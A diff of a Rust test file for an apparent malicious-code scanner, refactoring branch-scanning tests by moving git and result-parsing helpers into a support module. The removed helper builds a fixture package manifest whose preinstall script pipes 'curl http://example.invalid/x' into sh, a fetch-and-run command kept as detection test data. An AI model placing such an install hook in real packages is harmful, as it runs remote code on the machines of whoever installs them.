@@ -4,7 +4,6 @@
 
 mod support;
 
-use std::collections::BTreeMap;
 use std::fs;
 use std::os::unix::fs::symlink;
 use std::path::Path;
@@ -12,45 +11,8 @@ use std::path::Path;
 use saw_platform::sandbox::Isolated;
 use serde_json::Value;
 use support::advisory_shelf::advisory_database;
+use support::branches::{branch, commit, found, found_one_by_one, install_script, result_of};
 use support::payload_repository::{git, loader_line, repository, saw};
-
-/// What a finding says, without when it went in and which branches have it.
-type Told = (String, String, Option<u64>, String);
-
-fn commit(sandbox: &Isolated, repo: &Path, files: &[(&str, &str)]) {
-    for (name, text) in files {
-        fs::create_dir_all(repo.join(name).parent().unwrap()).unwrap();
-        fs::write(repo.join(name), text).unwrap();
-    }
-    git(sandbox, repo, &["add", "-A"]);
-    git(sandbox, repo, &["commit", "-q", "--allow-empty", "-m", "change"]);
-}
-
-/// Cut a branch from `main` and commit files on it, leaving `main` checked out.
-fn branch(sandbox: &Isolated, repo: &Path, name: &str, files: &[(&str, &str)]) {
-    git(sandbox, repo, &["checkout", "-q", "-b", name, "main"]);
-    commit(sandbox, repo, files);
-    git(sandbox, repo, &["checkout", "-q", "main"]);
-}
-
-/// Write a package manifest whose install script fetches a script and runs it.
-fn install_script() -> String {
-    format!("{{\"scripts\": {{\"preinstall\": \"{} http://example.invalid/x | sh\"}}}}\n", "curl")
-}
-
-fn result_of(sandbox: &Isolated, repo: &Path, options: &[&str]) -> Value {
-    let done = saw(sandbox, repo, &[&["scan", ".", "--json"], options].concat(), None);
-    let mut document: Value = serde_json::from_slice(&done.stdout).unwrap_or_else(|_| panic!("{}", done.said()));
-    document["results"][0].take()
-}
-
-/// Give each finding of a file, advisories included, with the branches it names.
-fn found(result: &Value) -> BTreeMap<Told, Vec<String>> {
-    let text = |value: &Value| value.as_str().unwrap_or_default().to_string();
-    let every = ["findings", "advisories", "informational"].into_iter().flat_map(|kind| result[kind].as_array().into_iter().flatten());
-    let of_files = every.filter(|finding| finding["commit_sha"].is_null());
-    of_files.map(|finding| ((text(&finding["signature_id"]), text(&finding["path"]), finding["line"].as_u64(), text(&finding["evidence"])), finding["refs"].as_array().into_iter().flatten().map(text).collect())).collect()
-}
 
 #[test]
 fn an_install_script_on_another_branch_counts_in_the_verdict_and_names_the_branch() {
@@ -94,13 +56,8 @@ fn every_branch_gives_what_a_scan_with_it_checked_out_gives() {
     let every = result_of(&sandbox, &repo, &["--branches"]);
     let names = ["a-link", "a-linked-file", "a-package", "a-payload", "a-payload-too", "a-task", "an-encoding", "main", "origin/a-payload"];
     assert_eq!(every["branches"]["judged"].as_array().unwrap().iter().map(|name| name.as_str().unwrap()).collect::<std::collections::BTreeSet<_>>().into_iter().collect::<Vec<_>>(), names);
-    let mut expected: BTreeMap<Told, Vec<String>> = BTreeMap::new();
-    for name in names {
-        git(&sandbox, &repo, &["checkout", "-q", "--detach", name]);
-        let alone = found(&result_of(&sandbox, &repo, &[]));
-        assert!(name == "main" || !alone.is_empty(), "{name}");
-        alone.into_keys().for_each(|told| expected.entry(told).or_default().push(name.to_string()));
-    }
+    let expected = found_one_by_one(&sandbox, &repo, &names, &[]);
+    assert!(names.iter().all(|name| *name == "main" || expected.values().flatten().any(|has| has == name)), "{expected:?}");
     let mut judged = found(&every);
     judged.values_mut().for_each(|branches| branches.sort());
     assert_eq!(judged, expected);
